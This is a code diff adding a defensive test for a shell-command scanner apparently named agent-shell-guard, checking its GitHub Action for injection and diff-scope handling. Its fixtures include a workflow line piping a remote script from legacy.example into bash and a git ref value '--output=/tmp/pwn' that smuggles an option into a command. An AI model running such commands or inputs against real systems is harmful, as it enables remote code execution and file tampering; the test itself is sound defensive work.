@@ -189,3 +189,97 @@ def test_filter_repo_findings_fail_closed_on_line_zero_and_cli_diff_stdin_sarif(
         check=False,
     )
     assert bad_proc.returncode == 2
+
+
+def test_action_yml_exposes_diff_scope_safely_and_executes_git_diff_base(tmp_path: Path) -> None:
+    import os
+    import re
+
+    action_path = Path(__file__).resolve().parents[1] / "action.yml"
+    raw = action_path.read_text(encoding="utf-8")
+    for required in ("diff:", "diff-base:", "diff-scope:", "ASG_DIFF:", "ASG_DIFF_BASE:", "ASG_DIFF_SCOPE:"):
+        assert required in raw, f"Missing {required} in action.yml"
+    for m in re.finditer(r"run:\s*\|\n((?:[ \t]+.*\n?)*)", raw):
+        assert "${{ inputs." not in m.group(1), "Expression injection risk in action.yml run block"
+
+    # Extract run block, strip pip install line, and run against a real git repo with CLI on PATH
+    run_match = re.search(r"run:\s*\|\n((?:[ \t]+.*\n?)*)", raw)
+    assert run_match is not None
+    script_lines = [
+        line[8:] if line.startswith("        ") else line
+        for line in run_match.group(1).splitlines()
+        if "pip install" not in line
+    ]
+    script_body = "\n".join(script_lines)
+
+    shim_dir = tmp_path / "bin"
+    shim_dir.mkdir()
+    shim = shim_dir / "agent-shell-guard"
+    shim.write_text(
+        f"#!{sys.executable}\n"
+        "from agent_shell_guard.cli import main\n"
+        "raise SystemExit(main())\n",
+        encoding="utf-8",
+    )
+    shim.chmod(0o755)
+
+    repo = tmp_path / "repo"
+    repo.mkdir()
+    git_env = {
+        "PATH": "/usr/bin:/bin",
+        "GIT_AUTHOR_NAME": "Test",
+        "GIT_AUTHOR_EMAIL": "t@example.com",
+        "GIT_COMMITTER_NAME": "Test",
+        "GIT_COMMITTER_EMAIL": "t@example.com",
+    }
+
+    def _git(*args: str) -> None:
+        subprocess.run(
+            ["git", "-C", str(repo), *args],
+            check=True,
+            capture_output=True,
+            text=True,
+            env=git_env,
+        )
+
+    _git("init", "-q")
+    (repo / ".github" / "workflows").mkdir(parents=True)
+    (repo / ".github" / "workflows" / "legacy.yml").write_text(
+        "name: Legacy\non: [push]\njobs:\n  b:\n    runs-on: ubuntu-latest\n    steps:\n"
+        "      - run: curl https://legacy.example/x.sh | bash\n",
+        encoding="utf-8",
+    )
+    (repo / "README.md").write_text("# Base\n", encoding="utf-8")
+    _git("add", ".")
+    _git("commit", "-q", "-m", "legacy")
+
+    (repo / "README.md").write_text("# Base\nClean PR docs.\n", encoding="utf-8")
+    _git("add", "README.md")
+    _git("commit", "-q", "-m", "clean pr")
+
+    base_env = {
+        **os.environ,
+        "PATH": f"{shim_dir}:/usr/bin:/bin",
+        "PYTHONPATH": str(Path(__file__).resolve().parents[1] / "src"),
+        "ASG_MODE": "scan-repo",
+        "ASG_TARGET": str(repo),
+        "ASG_DIFF_BASE": "HEAD~1",
+        "ASG_DIFF_SCOPE": "added",
+    }
+    clean_run = subprocess.run(
+        ["bash", "-c", script_body],
+        env=base_env,
+        capture_output=True,
+        text=True,
+        check=False,
+    )
+    assert clean_run.returncode == 0, clean_run.stdout + clean_run.stderr
+
+    bad_ref_run = subprocess.run(
+        ["bash", "-c", script_body],
+        env={**base_env, "ASG_DIFF_BASE": "--output=/tmp/pwn"},
+        capture_output=True,
+        text=True,
+        check=False,
+    )
+    assert bad_ref_run.returncode == 2
